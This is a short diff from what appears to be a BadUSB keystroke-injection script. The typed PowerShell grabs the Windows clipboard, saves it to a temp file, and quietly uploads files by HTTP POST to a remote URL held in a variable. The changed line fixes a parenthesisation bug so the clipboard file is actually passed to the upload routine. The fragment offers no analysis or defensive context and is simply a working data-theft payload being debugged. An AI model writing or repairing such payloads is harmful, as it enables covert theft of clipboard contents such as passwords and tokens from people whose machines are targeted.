@@ -16,5 +16,5 @@ STRING  boundary=$b");try{$w.UploadData($sg.w,'POST',$e.GetBytes($h)+$y+$e.GetBy
 STRING h{}}else{try{(New-Object
 STRING  Net.WebClient).UploadFile($sg.u,'POST',$f)|Out-Null}catch{}}};;$c=[Windows.Forms.Clipboard]::G
 STRING etText();$c|Out-File
-STRING  $env:TEMP\cb.txt -Encoding utf8;UD $env:TEMP+'\cb.txt'"
+STRING  $env:TEMP\cb.txt -Encoding utf8;UD ($env:TEMP+'\cb.txt')"
 ENTER
